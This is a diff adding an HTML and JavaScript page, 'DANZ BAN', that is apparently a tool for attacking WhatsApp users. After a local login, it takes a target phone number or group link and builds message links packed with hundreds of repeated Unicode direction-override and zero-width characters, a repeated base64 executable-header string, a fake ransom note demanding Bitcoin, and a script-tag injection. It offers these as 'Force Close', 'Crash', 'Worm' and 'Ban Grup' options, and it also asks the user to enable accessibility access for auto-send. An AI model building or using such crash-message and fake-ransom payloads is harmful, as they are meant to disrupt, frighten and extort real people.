@@ -1,0 +1,478 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>DANZ BAN</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
+
+        * { 
+            box-sizing: border-box; 
+            margin: 0; 
+            padding: 0; 
+            font-family: 'Inter', sans-serif; 
+            -webkit-tap-highlight-color: transparent; 
+        }
+
+        /* Tema Kertas Jadul (Sepia / Kuning Kecoklatan) */
+        body {
+            background-color: #e8d5b5;
+            color: #3e2723;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            overflow: hidden;
+            background-image: radial-gradient(#d4b896 1px, transparent 1px);
+            background-size: 20px 20px;
+        }
+
+        .container {
+            background-color: #f4e8d3;
+            border: 2px solid #c4a97d;
+            border-radius: 12px;
+            padding: 30px 25px;
+            width: 100%;
+            max-width: 400px;
+            box-shadow: 5px 5px 15px rgba(62, 39, 35, 0.2);
+            z-index: 1;
+            position: relative;
+            display: none;
+            opacity: 0;
+            transform: translateY(20px);
+        }
+
+        .container.active {
+            display: block;
+            animation: slideUp 0.5s ease forwards;
+        }
+
+        @keyframes slideUp {
+            0% { opacity: 0; transform: translateY(20px); }
+            100% { opacity: 1; transform: translateY(0); }
+        }
+
+        .header { text-align: center; margin-bottom: 25px; }
+        .header h1 { 
+            font-size: 26px; 
+            font-weight: 700; 
+            color: #4e342e; 
+            letter-spacing: 1.5px;
+            margin-bottom: 5px;
+            text-shadow: 1px 1px 0px #c4a97d;
+        }
+        .header p { 
+            font-size: 12px; 
+            color: #795548; 
+            letter-spacing: 0.5px;
+            font-weight: 500;
+        }
+
+        .input-group { margin-bottom: 15px; }
+        .input-group label { 
+            font-size: 13px; 
+            font-weight: 600; 
+            color: #5d4037; 
+            margin-bottom: 6px; 
+            display: block; 
+        }
+        
+        .input-group input, .input-group select {
+            width: 100%; 
+            padding: 12px 14px; 
+            background-color: #fdfbf7; 
+            border: 1px solid #c4a97d; 
+            border-radius: 8px; 
+            color: #3e2723; 
+            font-size: 14px; 
+            outline: none; 
+            transition: 0.2s;
+            font-weight: 500;
+        }
+        
+        .input-group input:focus, .input-group select:focus { 
+            border-color: #8d6e63; 
+            background-color: #fff;
+            box-shadow: 0 0 0 3px rgba(196, 169, 125, 0.3);
+        }
+
+        button.btn-main { 
+            background-color: #5d4037; 
+            color: #f4e8d3; 
+            padding: 14px; 
+            border-radius: 8px; 
+            width: 100%; 
+            font-weight: 600; 
+            font-size: 15px; 
+            margin-top: 10px; 
+            border: none; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            box-shadow: 2px 2px 0px #3e2723;
+        }
+        
+        button.btn-main:active { 
+            background-color: #3e2723;
+            transform: translate(2px, 2px); 
+            box-shadow: 0px 0px 0px #3e2723;
+        }
+
+        button.btn-outline {
+            background-color: transparent;
+            border: 2px solid #8d6e63;
+            color: #5d4037;
+            padding: 12px;
+            border-radius: 8px;
+            width: 100%;
+            font-weight: 600;
+            font-size: 14px;
+            margin-top: 10px;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        button.btn-outline:active { background-color: #e0d0b8; }
+
+        .link-text { 
+            text-align: center; 
+            font-size: 13px; 
+            color: #795548; 
+            margin-top: 20px; 
+            position: relative; 
+            z-index: 10; 
+        }
+        .link-text span { 
+            color: #5d4037; 
+            cursor: pointer; 
+            font-weight: 700; 
+            text-decoration: underline;
+            padding: 5px;
+        }
+
+        .log-box { 
+            background-color: #eaddcc; 
+            border: 1px dashed #a1887f;
+            border-radius: 8px; 
+            padding: 12px; 
+            margin-top: 20px; 
+            font-size: 12px; 
+            color: #4e342e; 
+            font-family: monospace; 
+            height: 80px; 
+            overflow-y: auto; 
+            font-weight: 500;
+        }
+
+        .target-toggle { 
+            display: flex; 
+            gap: 8px; 
+            margin-bottom: 20px; 
+            background-color: #eaddcc;
+            padding: 5px;
+            border-radius: 10px;
+            border: 1px solid #c4a97d;
+        }
+        .target-btn { 
+            flex: 1; 
+            padding: 10px; 
+            text-align: center; 
+            border-radius: 8px; 
+            font-size: 13px; 
+            font-weight: 600; 
+            color: #795548; 
+            cursor: pointer; 
+            transition: 0.2s; 
+        }
+        .target-btn.active { 
+            background-color: #f4e8d3; 
+            color: #3e2723; 
+            box-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+
+        .video-box { 
+            width: 100%; 
+            height: 120px; 
+            background-color: #eaddcc; 
+            border-radius: 10px; 
+            border: 2px dashed #a1887f; 
+            margin-bottom: 20px; 
+            position: relative; 
+            overflow: hidden; 
+            cursor: pointer; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+        }
+        .video-box video { width: 100%; height: 100%; object-fit: cover; display: none; }
+        .video-box video.active { display: block; }
+        .video-box span { position: absolute; color: #795548; font-size: 13px; font-weight: 600; z-index: 2; }
+
+        #page-login, #page-register { 
+            position: absolute; 
+            width: 100%; 
+            height: 100vh; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            top: 0; 
+            left: 0; 
+            background-color: #e8d5b5; 
+            z-index: 10; 
+            transition: opacity 0.4s; 
+        }
+        #page-register { display: none; opacity: 0; }
+    </style>
+</head>
+<body>
+
+    <!-- HALAMAN LOGIN -->
+    <div id="page-login">
+        <div class="container active" style="display: block; opacity: 1; transform: translateY(0);">
+            <div class="header">
+                <h1>DANZ BAN</h1>
+                <p>System Tools v1.0</p>
+            </div>
+            
+            <div class="video-box" onclick="document.getElementById('file-video-login').click()">
+                <video id="vid-login" autoplay loop muted playsinline></video>
+                <span>Tap untuk Foto Live</span>
+                <input type="file" id="file-video-login" accept="video/*" onchange="setVideo(this, 'vid-login')" style="display:none;">
+            </div>
+
+            <div class="input-group">
+                <label>Username</label>
+                <input type="text" id="login-user" placeholder="Masukkan ID">
+            </div>
+            <div class="input-group">
+                <label>Password</label>
+                <input type="password" id="login-pass" placeholder="Masukkan Sandi">
+            </div>
+            
+            <button class="btn-main" onclick="login()">LOGIN</button>
+            <p class="link-text">Belum punya akun? <span onclick="showRegister()">Daftar</span></p>
+        </div>
+    </div>
+
+    <!-- HALAMAN REGISTER -->
+    <div id="page-register">
+        <div class="container" style="display: block; opacity: 1; transform: translateY(0);">
+            <div class="header">
+                <h1>Buat Akun</h1>
+                <p>DANZ BAN SYSTEM</p>
+            </div>
+            <div class="input-group">
+                <label>Username Baru</label>
+                <input type="text" id="reg-user" placeholder="Ketik Username">
+            </div>
+            <div class="input-group">
+                <label>Password Baru</label>
+                <input type="password" id="reg-pass" placeholder="Ketik Sandi">
+            </div>
+            <button class="btn-main" onclick="register()">DAFTAR & MASUK</button>
+            <p class="link-text">Sudah punya akun? <span onclick="showLogin()">Login</span></p>
+        </div>
+    </div>
+
+    <!-- HALAMAN UTAMA -->
+    <div id="page-main" style="display: none;">
+        <div class="container">
+            <div class="header">
+                <h1>DANZ BAN</h1>
+                <p id="user-display">Welcome, User</p>
+            </div>
+
+            <div class="video-box" style="height: 80px;" onclick="document.getElementById('file-video-main').click()">
+                <video id="vid-main" autoplay loop muted playsinline></video>
+                <span>Foto Live</span>
+                <input type="file" id="file-video-main" accept="video/*" onchange="setVideo(this, 'vid-main')" style="display:none;">
+            </div>
+
+            <div class="target-toggle">
+                <div id="btnTargetPribadi" class="target-btn active" onclick="setTarget('pribadi')">Nomor Pribadi</div>
+                <div id="btnTargetGrup" class="target-btn" onclick="setTarget('grup')">Grup WA</div>
+            </div>
+
+            <div class="input-group">
+                <label id="labelTarget">Nomor Target WA</label>
+                <input type="text" id="targetInput" placeholder="628123456789">
+            </div>
+
+            <div id="fiturPribadi">
+                <div class="input-group">
+                    <label>Pilih Fitur</label>
+                    <select id="bugTypePribadi">
+                        <option value="forceclose">Force Close</option>
+                        <option value="crash">Crash System</option>
+                        <option value="malware">🦠 Malware Berbahaya (Worm)</option>
+                    </select>
+                </div>
+            </div>
+
+            <div id="fiturGrup" style="display: none;">
+                <div class="input-group">
+                    <label>Pilih Fitur Grup</label>
+                    <select id="bugTypeGrup">
+                        <option value="javascript">JavaScript Inject</option>
+                        <option value="bangrup">Ban Grup</option>
+                    </select>
+                </div>
+            </div>
+
+            <button class="btn-main" onclick="eksekusiBug()">EKSEKUSI</button>
+            
+            <button class="btn-outline" onclick="aktifkanAutoSend()">⚙️ Aktifkan Auto-Send</button>
+
+            <div class="log-box" id="logBox">> Sistem siap.<br>> Menunggu target...</div>
+        </div>
+    </div>
+
+    <script>
+        // --- DATABASE LOKAL ---
+        function getUsers() { let users = localStorage.getItem('danzBanUsers'); return users ? JSON.parse(users) : []; }
+        function saveUsers(users) { localStorage.setItem('danzBanUsers', JSON.stringify(users)); }
+
+        // --- NAVIGASI ---
+        function showRegister() { 
+            document.getElementById('page-login').style.opacity = '0'; 
+            setTimeout(() => { 
+                document.getElementById('page-login').style.display = 'none'; 
+                document.getElementById('page-register').style.display = 'flex'; 
+                document.getElementById('page-register').style.opacity = '1'; 
+            }, 300); 
+        }
+        
+        function showLogin() { 
+            document.getElementById('page-register').style.opacity = '0'; 
+            setTimeout(() => { 
+                document.getElementById('page-register').style.display = 'none'; 
+                document.getElementById('page-login').style.display = 'flex'; 
+                document.getElementById('page-login').style.opacity = '1'; 
+            }, 300); 
+        }
+        
+        function showMain(user) { 
+            document.getElementById('page-login').style.opacity = '0'; 
+            setTimeout(() => { 
+                document.getElementById('page-login').style.display = 'none'; 
+                document.getElementById('page-main').style.display = 'flex'; 
+                document.getElementById('user-display').innerText = "Welcome, " + user; 
+                document.querySelector('#page-main .container').classList.add('active'); 
+            }, 300); 
+        }
+
+        // --- LOGIKA AKUN ---
+        function register() {
+            const user = document.getElementById('reg-user').value.trim();
+            const pass = document.getElementById('reg-pass').value.trim();
+            if(!user || !pass) return alert("Isi semua kolom!");
+            let users = getUsers();
+            if(users.find(u => u.username === user)) return alert("Username sudah dipakai!");
+            users.push({ username: user, password: pass });
+            saveUsers(users);
+            alert("Akun berhasil dibuat!");
+            showMain(user);
+        }
+
+        function login() {
+            const user = document.getElementById('login-user').value.trim();
+            const pass = document.getElementById('login-pass').value.trim();
+            if(!user || !pass) return alert("Isi username dan password!");
+            let users = getUsers();
+            const found = users.find(u => u.username === user && u.password === pass);
+            if(found) { showMain(user); } else { alert("Akun tidak terdaftar atau password salah!"); }
+        }
+
+        // --- VIDEO LIVE ---
+        function setVideo(input, vidId) { 
+            if (input.files && input.files[0]) { 
+                const url = URL.createObjectURL(input.files[0]); 
+                const vid = document.getElementById(vidId); 
+                vid.src = url; 
+                vid.classList.add('active'); 
+                vid.play(); 
+                input.parentElement.querySelector('span').style.display = 'none'; 
+            } 
+        }
+
+        // --- LOGIKA TOOLS ---
+        let currentTarget = 'pribadi';
+        function addLog(msg) { const logBox = document.getElementById('logBox'); logBox.innerHTML += `> ${msg}<br>`; logBox.scrollTop = logBox.scrollHeight; }
+        
+        function setTarget(type) { 
+            currentTarget = type; 
+            document.getElementById('btnTargetPribadi').classList.remove('active'); 
+            document.getElementById('btnTargetGrup').classList.remove('active'); 
+            if (type === 'pribadi') { 
+                document.getElementById('btnTargetPribadi').classList.add('active'); 
+                document.getElementById('fiturPribadi').style.display = 'block'; 
+                document.getElementById('fiturGrup').style.display = 'none'; 
+                document.getElementById('labelTarget').innerText = 'Nomor Target WA'; 
+                document.getElementById('targetInput').placeholder = '628123456789'; 
+            } else { 
+                document.getElementById('btnTargetGrup').classList.add('active'); 
+                document.getElementById('fiturPribadi').style.display = 'none'; 
+                document.getElementById('fiturGrup').style.display = 'block'; 
+                document.getElementById('labelTarget').innerText = 'Link Undangan Grup'; 
+                document.getElementById('targetInput').placeholder = 'https://chat.whatsapp.com/...'; 
+            } 
+        }
+
+        function aktifkanAutoSend() { 
+            addLog("Membuka pengaturan aksesibilitas..."); 
+            try { 
+                if (window.Android) { window.Android.bukaPengaturanAksesibilitas(); } 
+                else { alert("Buka Pengaturan HP > Aksesibilitas > Nyalakan 'DANZ BAN'"); } 
+            } catch (e) { addLog("Error: " + e.message); } 
+        }
+
+        function eksekusiBug() {
+            const target = document.getElementById('targetInput').value.trim();
+            if (!target) return addLog("ERROR: Target kosong!");
+            let payload = ""; let waUrl = "";
+            
+            if (currentTarget === 'pribadi') {
+                const type = document.getElementById('bugTypePribadi').value;
+                if (type === 'forceclose') {
+                    payload = "%E2%80%AE%E2%80%AD%E2%80%AC%E2%80%8F%E2%80%8E".repeat(300) + "%0A*SYSTEM ERROR*";
+                    waUrl = `https://wa.me/${target}?text=${payload}`;
+                } else if (type === 'crash') {
+                    const b64Malware = "TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAgAAAAA4fug4AtAnNIbgBTM0hVGhpcyBwcm9ncmFtIGNhbm5vdCBiZSBydW4gaW4gRE9TIG1vZGUuDQ0KJAAAAAAAAABQRQAATAEDAKS";
+                    payload = b64Malware.repeat(20) + "%0A" + "%E2%80%AE".repeat(100);
+                    waUrl = `https://wa.me/${target}?text=${payload}`;
+                } else if (type === 'malware') {
+                    // Payload Malware Berbahaya (Worm) - Base64 + Ransomware Text
+                    const wormCode = "TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAgAAAAA4fug4AtAnNIbgBTM0hVGhpcyBwcm9ncmFtIGNhbm5vdCBiZSBydW4gaW4gRE9TIG1vZGUuDQ0KJAAAAAAAAABQRQAATAEDAKS";
+                    const ransomText = "%0A*%F0%9F%94%92%20SYSTEM%20INFECTED%20%F0%9F%94%92*%0A" +
+                                       "Your device has been infected with DANZ BAN Worm.%0A" +
+                                       "All data is encrypted. Send 0.1 BTC to decrypt.";
+                    
+                    payload = wormCode.repeat(30) + 
+                              "%0A" + 
+                              "%E2%80%AE%E2%80%AD%E2%80%AC%E2%80%8F%E2%80%8E".repeat(100) + 
+                              ransomText + 
+                              "%0A" + 
+                              "%E2%80%8B%E2%80%8C%E2%80%8D".repeat(200);
+                    
+                    waUrl = `https://wa.me/${target}?text=${payload}`;
+                }
+            } else if (currentTarget === 'grup') {
+                const type = document.getElementById('bugTypeGrup').value;
+                if (!target.includes("chat.whatsapp.com")) return addLog("ERROR: Link grup nggak valid!");
+                if (type === 'javascript') {
+                    const jsCode = "<script>alert('DANZ BAN');</script>";
+                    payload = "%E2%80%AE".repeat(150) + "%0A" + encodeURIComponent(jsCode) + "%0A*DANZ BAN*" + "%0A" + "%E2%80%8B".repeat(300);
+                    waUrl = `https://api.whatsapp.com/send?text=${payload}`;
+                } else if (type === 'bangrup') {
+                    payload = "%E2%80%AE".repeat(200) + "%0A*GRUP INI DI-BAN OLEH DANZ BAN*";
+                    waUrl = `https://api.whatsapp.com/send?text=${payload}`;
+                }
+            }
+            
+            addLog("Mengeksekusi...");
+            try { if (window.Android) { window.Android.bukaWhatsApp(waUrl); } else { window.location.href = waUrl; } } catch (e) { addLog("Error: " + e.message); }
+            setTimeout(() => { addLog("Payload terkirim."); }, 1500);
+        }
+    </script>
+</body>
+  </html>
